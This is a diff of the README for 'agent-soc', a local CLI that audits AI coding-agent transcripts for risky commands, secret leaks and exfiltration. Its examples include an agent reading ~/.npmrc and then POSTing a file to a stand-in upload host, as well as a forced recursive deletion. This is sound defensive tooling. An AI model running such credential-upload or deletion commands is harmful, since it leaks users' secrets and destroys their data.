@@ -1,126 +1,75 @@
 # agent-soc
 
-**Replay what your coding agent did before a risky command.**
+**Audit what your coding agent actually did — catch risky commands, secret leaks, and exfil attempts before they slip through.**
 
-A transcript shows a `curl` call. A repository diff shows what changed on disk.
-Neither view alone tells you which earlier read to investigate. `agent-soc`
-links a sensitive read to a later outbound attempt in the same session and
-points you back to both transcript lines. The link is a lead: it cannot prove
-that a command ran or that any bytes left the machine.
+`agent-soc` is a local-first security audit CLI for AI coding agent transcripts. It scans recorded sessions from **Claude Code, Codex, OpenCode, Gemini CLI, and Copilot CLI**, flags dangerous behavior with masked evidence, and runs entirely on your machine (no network calls). It reviews activity after the fact; it does not block actions.
 
-Audit **Claude Code, Codex or OpenCode** transcripts locally. The scanner
-masks sensitive excerpts and makes no network calls. It reviews recorded
-activity after the fact; it cannot block actions. Rules are experimental
-and pattern-based. See [limitations](#limitations).
+## 30-second quickstart
 
-## Why not just a viewer, a hook, or a diff review?
+Requires Python 3.10+.
 
-| Adjacent approach | It answers | What this adds |
-| --- | --- | --- |
-| Transcript viewer | What happened, in order? | Severity, confidence, masked evidence and a link from a read to a later outbound attempt |
-| Hook or sandbox | Can this call be stopped? | A post-hoc audit of what was already recorded; it cannot block |
-| Model red team or eval | Is the model unsafe in general? | What this agent session actually did |
-| Diff or code review | What changed in the repo? | The reads and outbound attempts that never appear in a diff |
+```sh
+pip install agent-soc
+agent-soc demo
+```
+
+What you see: an offline audit of 6 synthetic calls (no local sessions read, no sample commands executed) — **4 findings** (2 critical, 2 medium), with rule IDs, evidence locations, and masked context. Expect **4 findings**: 1 medium at line 4, 2 critical at line 5 and 1 medium at line 6.
+
+```text
+$ agent-soc demo
+Synthetic demo: no local sessions read or sample commands executed.
+...
+- Sessions scanned: **1**
+- Tool calls analyzed: **6**
+- Findings: **4**
+
+| Severity | Rule | Title | Count | First evidence |
+| --- | --- | --- | --- | --- |
+| critical | `EXTERNAL_DATA_TRANSFER` | Outbound data transfer with upload indicators | 1 | `demo.jsonl:5` |
+| critical | `POSSIBLE_EXFIL_CHAIN` | Sensitive reference followed by outbound transfer request | 1 | `demo.jsonl:5` |
+| medium | `CREDENTIAL_ACCESS` | Stored credentials read | 1 | `demo.jsonl:4` |
+| medium | `DESTRUCTIVE_RM` | Recursive forced deletion | 1 | `demo.jsonl:6` |
+```
+
+Next step (audit your own local sessions):
+
+```sh
+agent-soc sessions --limit 10   # list local transcript metadata only
+agent-soc scan --latest         # audit the most recent session (Markdown report)
+```
+
+Want the same demo without installing? `uvx --from agent-soc agent-soc demo`
+
+## What it catches (concrete examples)
+
+These are real `agent-soc` rules/findings (the demo above reproduces the first three):
+
+- **Credential read then outbound upload** (`CREDENTIAL_ACCESS` → `EXTERNAL_DATA_TRANSFER` / `POSSIBLE_EXFIL_CHAIN`): a session reads `~/.npmrc`, then runs `curl -X POST -d @/tmp/out.txt https://example.invalid/upload`. agent-soc reports the sensitive read, the upload attempt, and a critical same-session correlation linking them (`demo.jsonl:4` → `demo.jsonl:5`).
+- **Destructive deletion** (`DESTRUCTIVE_RM`): `rm -rf /project/build` is flagged with severity based on target (critical for `/`/home/system, high outside workspace, medium inside workspace, low in temp dirs). Related rules also cover disk wipes, DB destruction, and cloud resource deletion.
+- **Secrets exposed in agent activity** (`SECRET_IN_COMMAND` / `SECRET_IN_TOOL_OUTPUT` / `SECRET_IN_FILE_WRITE`): known token formats and secret-like assignments in commands, tool results, or file writes are detected and masked in evidence.
+
+## Why this instead of plain logs or `grep`
+
+- **Session-aware, not just text matching.** `grep` can find a string; agent-soc understands tool calls and correlates events (e.g. sensitive read followed by outbound transfer) within the same session.
+- **Security signal, not raw noise.** Findings include rule ID, severity, confidence, evidence location, and masked excerpts/remediation — not just matching lines.
+- **Built for agent transcripts.** Parses Claude Code/Codex/OpenCode/Gemini CLI/Copilot CLI session formats, including tool status and workspace context used by scope-aware rules.
+- **Actionable outputs.** Human-readable Markdown, JSON, SARIF, and JUnit; CI gating with `--fail-on`; policy config and baselines for tuning.
+- **Private by default.** Reads local files only and makes no network calls. Findings are evidence indicators, not proof of compromise.
 
 ## Replay an incident offline
 
 [**Investigate a build change on GitHub**](https://github.com/cynkai/agent-soc/blob/main/docs/investigate.md) (no download)
 · [Download the offline player](https://github.com/cynkai/agent-soc/raw/refs/heads/main/docs/demo.html)
-· [Mobile screenshot](https://github.com/cynkai/agent-soc/raw/refs/heads/main/docs/demo-mobile.png)
-· [Watch the read and both critical findings (6-second GIF)](https://github.com/cynkai/agent-soc/raw/refs/heads/main/docs/replay.gif)
-
-### Try the audit without a checkout
-
-`agent-soc` is [published on PyPI](https://pypi.org/project/agent-soc/).
-With [uv](https://docs.astral.sh/uv/getting-started/installation/) and Python
-3.10+ available, audit 6 synthetic calls in a temporary environment.
-No Git checkout or permanent `agent-soc` installation is needed.
+· [6-second replay GIF](https://github.com/cynkai/agent-soc/raw/refs/heads/main/docs/replay.gif)
 
 ```sh
-uvx --from agent-soc agent-soc demo
+agent-soc demo -o replay.html        # generate the offline replay locally
+agent-soc replay --latest -o incident.html  # replay your newest local session
 ```
-
-**Before running:** `uvx` downloads and executes the published package with
-your user permissions. Review the package sources you use. The demo itself
-runs offline without reading local sessions or executing the recorded
-commands.
-
-**Prefer pip?** In an activated, disposable Python 3.10+ virtual environment,
-install the published package. It stays installed in that environment.
-
-```sh
-python -m pip install --no-cache-dir agent-soc
-agent-soc demo
-```
-
-**Prefer a pinned archive?** To run a reviewable snapshot instead, use the
-`v0.4.1` release commit from the GitHub archive. This downloads and executes
-code with your user permissions, and each run needs network access to GitHub
-and your package index. The pin covers the project, not its build or runtime
-dependencies.
-
-```sh
-uvx --isolated --no-cache --from https://github.com/cynkai/agent-soc/archive/5c54ab96c9ac862e03877ef872ab955d63156880.zip agent-soc demo
-```
-
-In an activated, disposable Python 3.10+ virtual environment, you can install
-the same snapshot instead. It stays installed in that environment.
-
-```sh
-python -m pip install --no-cache-dir https://github.com/cynkai/agent-soc/archive/5c54ab96c9ac862e03877ef872ab955d63156880.zip
-agent-soc demo
-```
-
-Before running either archive command, review the
-[pinned revision](https://github.com/cynkai/agent-soc/tree/5c54ab96c9ac862e03877ef872ab955d63156880)
-and trust the package sources you use.
-
-Already [installed](#install)? Run:
-
-```sh
-agent-soc demo
-```
-
-Expect **4 findings**: 1 medium at line 4, 2 critical at line 5 and 1 medium at line 6.
-Version 0.4.1 shows only the last three.
-The report includes sample arguments and paths. The HTML player masks them.
-Open the downloaded HTML and expand **Walkthrough: what a diff misses**,
-or start at event 1, Tab to **Next finding** and press Enter three times.
 
 ![Event 5 of 6: the curl attempt triggers two critical findings, including a reference to the read at line 4](https://github.com/cynkai/agent-soc/raw/refs/heads/main/docs/demo.png)
 
-Combine severity and **Tool status** to narrow the finding shortcuts.
-The slider still covers every event.
-**Reset filter** keeps the current event.
-
-To generate the player locally, append `-o replay.html` to the `uvx` command
-above or run `agent-soc demo -o replay.html` after installation. Open the
-new file in a browser.
-
-<details>
-<summary>Maintainers: verify a quickstart update</summary>
-
-Review the public commit, then update both archive URLs and the review link.
-From a trusted checkout run `python tests/test_quickstart.py FULL_COMMIT_SHA`
-with the reviewed 40-character SHA. This downloads and runs the pinned demo
-via `uvx` and compares the generated player with `docs/demo.html`. Ordinary
-pytest runs only check the links offline.
-
-</details>
-
-After installation: `agent-soc replay session.jsonl -o incident.html`, or
-`agent-soc replay --latest -o incident.html` for the newest session.
-`agent-soc replay --latest --since 7d -o incident.html` picks the newest session
-whose file modification time is within that period. `--since` and `--until`
-accept a duration like `24h`, `7d` or `2w`, or a local date like `2026-12-20`;
-they are only valid with `--latest`.
-Use a new output path. The player groups sessions in parser order, advances
-after 1 second (6.5 seconds on flagged calls) and uses default rules.
-Seeking pauses playback. File numbers reset per
-session. Only selected executable names, tool categories, line numbers and
-finding labels with fixed rule guidance are shown; arguments, paths, results and chat stay out of the
-HTML. Review the activity pattern before sharing. Findings flag attempts;
-they cannot establish whether an upload succeeded.
+The HTML replay shows only selected executable names, tool categories, line numbers, and finding labels with fixed rule guidance; arguments, paths, results, and chat stay out of the HTML. Review the activity pattern before sharing.
 
 ## What it detects
 
@@ -179,24 +128,50 @@ agent-soc --help
 Releases are published on PyPI: <https://pypi.org/project/agent-soc/>.
 No npm package is published; the npm name is a separate decision.
 
-## Quick start
+<details>
+<summary>Prefer a pinned archive (reviewable snapshot)?</summary>
+
+To run a reviewable snapshot instead, use the
+`v0.4.1` release commit from the GitHub archive. This downloads and executes
+code with your user permissions, and each run needs network access to GitHub
+and your package index. The pin covers the project, not its build or runtime
+dependencies.
+
+```sh
+uvx --isolated --no-cache --from https://github.com/cynkai/agent-soc/archive/5c54ab96c9ac862e03877ef872ab955d63156880.zip agent-soc demo
+```
+
+In an activated, disposable Python 3.10+ virtual environment, you can install
+the same snapshot instead. It stays installed in that environment.
+
+```sh
+python -m pip install --no-cache-dir https://github.com/cynkai/agent-soc/archive/5c54ab96c9ac862e03877ef872ab955d63156880.zip
+agent-soc demo
+```
+
+Before running either archive command, review the
+[pinned revision](https://github.com/cynkai/agent-soc/tree/5c54ab96c9ac862e03877ef872ab955d63156880)
+and trust the package sources you use.
+
+Maintainers: from a trusted checkout run `python tests/test_quickstart.py FULL_COMMIT_SHA`
+with the reviewed 40-character SHA. This downloads and runs the pinned demo
+via `uvx` and compares the generated player with `docs/demo.html`. Ordinary
+pytest runs only check the links offline.
+
+</details>
+
+## More CLI examples
 
 ```bash
-# 1. See which Claude Code transcripts exist on this machine (metadata only)
-agent-soc sessions --limit 10
-
-# 2. Audit the most recent Claude Code session (Markdown to stdout)
-agent-soc scan --latest
-
-# 3. Audit specific files/directories and write report files
+# Audit a specific transcript and write JSON/Markdown/SARIF/JUnit reports
 agent-soc scan ~/.claude/projects/<project>/<session>.jsonl \
   --json report.json --md report.md --sarif report.sarif \
   --junit report.xml --format json
 
-# 4. CI / pre-commit gate: exit 2 if high or critical findings exist
+# CI / pre-commit gate: exit 2 if high or critical findings exist
 agent-soc scan <transcript.jsonl> --quiet --fail-on high
 
-# 5. List detection rules
+# List detection rules (machine-readable)
 agent-soc rules --json
 ```
 
